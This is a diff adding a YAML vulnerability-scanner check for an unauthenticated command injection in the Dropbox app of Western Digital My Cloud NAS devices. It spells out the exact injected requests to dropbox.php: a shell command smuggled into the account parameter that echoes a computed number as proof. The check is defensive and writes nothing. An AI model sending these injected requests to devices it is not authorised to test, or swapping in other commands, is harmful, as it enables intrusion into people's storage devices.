@@ -1,0 +1,109 @@
+# Western Digital My Cloud — Dropbox app dropbox.php unauthenticated command injection (no CVE)
+#
+# /Dropbox/php/dropbox.php of the Dropbox app shipped with Western Digital My Cloud NAS devices passes the
+# `account` parameter of the getBlacklist command to a shell, so ";<command>;" in it runs a command as the web
+# server user. No authentication is needed.
+#
+# Detection (QoD 97):
+#   GET /Dropbox/php/dropbox.php?cmd=getBlacklist&account=;echo NOCTIS$((A-B)); (percent-encoded), with A and B
+#   random six-digit numbers. Only a device that ran the command prints NOCTIS followed by the difference A-B,
+#   a value that is never sent, so a page that reflects the query cannot match. If the shell lacks $((..)), the
+#   proof is retried with `expr A - B`.
+# The command only prints a number; nothing is written on the device. Because it executes a command the feed is
+# tagged intrusive (category rce).
+#
+# Ported from OpenVAS/Greenbone NVT 2017/gb_wd_mycloud_dropbox_rce.nasl. Differences: the NASL runs `id` and
+# matches uid/gid; this feed prints a computed value instead, and does not need a prior product detection (the
+# computed proof is specific).
+uid: 3f8c1b72-a094-4d5e-b6e3-8c27d1a95f40
+name: "Western Digital My Cloud Dropbox app dropbox.php command injection"
+description: |
+  The Dropbox app of Western Digital My Cloud NAS devices passes the account parameter of /Dropbox/php/dropbox.php
+  (command getBlacklist) to a shell, which lets an unauthenticated attacker run operating system commands.
+
+  The check requests that script with an account value that ends the intended command and echoes NOCTIS followed
+  by the difference of two random numbers, computed by the shell (and, if that gives no proof, by expr). The finding
+  fires only when the reply is a 200 page showing that difference, which proves the command ran; a page that echoes
+  the request cannot produce it. The command only prints a number and writes nothing.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [western-digital, wd, mycloud, nas, dropbox, rce, command-injection, pre-auth, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/exploits/41822"
+  # OpenVAS/Greenbone NASL 2017/gb_wd_mycloud_dropbox_rce.nasl
+
+steps:
+  - id: build
+    action: script
+    code: |
+      let a = rand_int(800000, 999999);
+      let b = rand_int(100000, 299999);
+      let d = a - b;
+      let pre = "/Dropbox/php/dropbox.php?cmd=getBlacklist&account=%3Becho%20NOCTIS";
+      #{ want: "NOCTIS" + d,
+         p1: pre + "%24((" + a + "-" + b + "))%3B",
+         p2: pre + "%60expr%20" + a + "%20-%20" + b + "%60%3B" }
+    store_as: q
+
+  - id: init-r1
+    action: set_var
+    var_name: r1
+    var_value: {status: 0, body: ""}
+
+  - id: init-r2
+    action: set_var
+    var_name: r2
+    var_value: {status: 0, body: ""}
+
+  - id: run1
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{q.p1}}"
+    headers:
+      Accept: "application/xml, text/xml, */*; q=0.01"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: r1
+
+  - id: run2
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{q.p2}}"
+    headers:
+      Accept: "application/xml, text/xml, */*; q=0.01"
+    condition: '!(r1.status == 200 && type_of(r1.body) == "string" && stridx(r1.body, q.want) >= 0)'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: r2
+
+  - id: check
+    action: script
+    code: |
+      let b1 = if type_of(r1.body) == "string" { r1.body } else { "" };
+      let b2 = if type_of(r2.body) == "string" { r2.body } else { "" };
+      #{ ok: (r1.status == 200 && stridx(b1, q.want) >= 0) || (r2.status == 200 && stridx(b2, q.want) >= 0) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Western Digital My Cloud Dropbox app dropbox.php command injection"
+        description: "dropbox.php of the My Cloud Dropbox app ran a shell command injected through the account parameter: the page printed the difference of two random numbers that was computed on the device and never sent, which proves unauthenticated command execution."
+        remediation: "Update the Western Digital My Cloud firmware to a release that fixes the Dropbox app, or remove the app, and keep the device off untrusted networks."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "GET /Dropbox/php/dropbox.php with an injected echo NOCTIS<A-B> returned the device-computed value {{q.want}}"
+      stop: true
